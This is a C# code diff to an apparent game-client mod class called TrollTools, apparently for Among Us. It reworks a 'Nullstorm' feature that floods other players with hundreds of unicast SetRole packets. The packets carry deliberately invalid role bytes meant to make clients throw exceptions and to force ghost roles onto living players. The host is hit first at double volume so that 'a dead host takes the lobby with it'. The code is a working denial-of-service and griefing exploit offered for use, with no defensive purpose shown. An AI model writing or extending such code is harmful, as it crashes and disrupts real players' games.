@@ -27,14 +27,24 @@ internal static class TrollTools
     private static float overflowEnds;
     private static float nextOverflowWave;
 
-    // Exact Nocturne Nullstorm packet format.
+    // Nullstorm: unicast GameDataTo carrying a hostile SetRole flood.
     private const byte UnicastId = 6;
     private const byte BodyId = 2;
-    private const byte GarbageOp = 13;
-    private const int PayloadLength = 1000;
+    private const byte SetRoleOp = 0x0E;
     private const int BurstsPerTarget = 7;
     private const int PacketsPerBurst = 50;
+    private const int HostExtraBursts = 7;
     private const uint RussianFilter = 8u;
+
+    // Deliberately hostile role bytes. 255 is outside RoleTypes so the
+    // client's role lookup runs off the end of its table and throws.
+    // 6 and 7 are the ghost roles, which force ghost assignment onto a
+    // living player. The rest keep flipping crewmate/impostor so the role
+    // behaviour, kill button and HUD banner are rebuilt every packet.
+    private static readonly byte[] NullstormRoles =
+    {
+        255, 6, 7, 1, 0, 2, 3, 4, 5
+    };
 
     // Nullstorm is armed so it can be pressed before joining a lobby.
     private static bool nullstormArmed;
@@ -42,6 +52,7 @@ internal static class TrollTools
     private static int nullstormGameId;
     private static float nullstormReadyAt;
 
+    private static int nullstormRoleIndex;
     private static float nextNullstormProbe;
     private static string nullstormReason;
 
@@ -336,6 +347,7 @@ internal static class TrollTools
             return;
 
         var targets = new List<PlayerControl>();
+        PlayerControl host = null;
 
         foreach (PlayerControl player in PlayerControl.AllPlayerControls)
         {
@@ -349,6 +361,9 @@ internal static class TrollTools
             if (player.OwnerId == client.ClientId)
                 continue;
 
+            if (player.AmHost)
+                host = player;
+
             targets.Add(player);
         }
 
@@ -359,31 +374,52 @@ internal static class TrollTools
         // automatically fire a second time.
         nullstormArmed = false;
 
-        // Do not add skin RPC traffic to Nocturne's original burst.
+        // Do not add skin RPC traffic to the burst.
         StopSkinOverflow();
 
         nullstormSending = true;
 
         try
         {
+            nullstormRoleIndex = 0;
+
             int hits = 0;
+            int sent = 0;
+
+            // Host first, at double volume, while the socket has no backlog.
+            // A dead host takes the lobby with it, so this lands before the
+            // send buffer can choke on the rest.
+            if (host != null &&
+                host.Data != null &&
+                !host.Data.Disconnected)
+            {
+                SendNullstormTo(
+                    client,
+                    host,
+                    BurstsPerTarget + HostExtraBursts
+                );
+
+                sent +=
+                    (BurstsPerTarget + HostExtraBursts) * PacketsPerBurst;
+
+                hits++;
+            }
 
             foreach (PlayerControl target in targets)
             {
-                if (target == null ||
+                if (target == host ||
+                    target == null ||
                     target.Data == null ||
                     target.Data.Disconnected)
                 {
                     continue;
                 }
 
-                // This is the important part:
                 // No 0.04s packet pacing and no 0.08s burst pacing.
-                // Nocturne sends all seven bursts immediately.
-                for (int burst = 0; burst < BurstsPerTarget; burst++)
-                {
-                    SendNullstormTo(client, target);
-                }
+                // All bursts go out immediately.
+                SendNullstormTo(client, target, BurstsPerTarget);
+
+                sent += BurstsPerTarget * PacketsPerBurst;
 
                 hits++;
             }
@@ -391,8 +427,8 @@ internal static class TrollTools
             if (hits > 0)
             {
                 Say(
-                    $"Nullstorm sent Nocturne's original 350-packet " +
-                    $"burst to {hits} player(s)."
+                    $"Nullstorm sent {sent} hostile setrole packets to " +
+                    $"{hits} player(s), host first."
                 );
             }
         }
@@ -496,41 +532,51 @@ internal static class TrollTools
 
     private static void SendNullstormTo(
         InnerNetClient net,
-        PlayerControl target)
+        PlayerControl target,
+        int bursts)
     {
-        // These values are captured separately for every burst, just as
-        // Nocturne's SendTo() does.
+        // Captured once per target so a mid-flood disconnect cannot move
+        // the envelope onto a different object.
         int gameId = net.GameId;
-        int ownerId = target.OwnerId;
+        int senderId = net.ClientId;
+        int recipientId = target.ClientId;
         uint netId = target.NetId;
 
-        for (int i = 0; i < PacketsPerBurst; i++)
+        for (int burst = 0; burst < bursts; burst++)
         {
-            MessageWriter writer =
-                MessageWriter.Get(SendOption.Reliable);
-
-            try
+            for (int i = 0; i < PacketsPerBurst; i++)
             {
-                writer.StartMessage(UnicastId);
-                writer.Write(gameId);
-                writer.WritePacked(ownerId);
+                byte role =
+                    NullstormRoles[
+                        nullstormRoleIndex++ % NullstormRoles.Length
+                    ];
 
-                writer.StartMessage(BodyId);
-                writer.WritePacked(netId);
-                writer.Write(GarbageOp);
+                MessageWriter writer =
+                    MessageWriter.Get(SendOption.Reliable);
 
-                // Keep Nocturne's payload exactly: 1000 'A' characters
-                // followed by this packet's index from 0 through 49.
-                writer.Write(new string('A', PayloadLength) + i);
+                try
+                {
+                    writer.StartMessage(UnicastId);
+                    writer.Write(gameId);
+                    writer.WritePacked(senderId);
+                    writer.Write(recipientId);
 
-                writer.EndMessage();
-                writer.EndMessage();
+                    writer.StartMessage(BodyId);
+                    writer.WritePacked(netId);
 
-                net.SendOrDisconnect(writer);
-            }
-            finally
-            {
-                writer.Recycle();
+                    writer.Write(SetRoleOp);
+                    writer.Write(role);
+                    writer.Write(role != 0 && role != 255);
+
+                    writer.EndMessage();
+                    writer.EndMessage();
+
+                    net.SendOrDisconnect(writer);
+                }
+                finally
+                {
+                    writer.Recycle();
+                }
             }
         }
     }
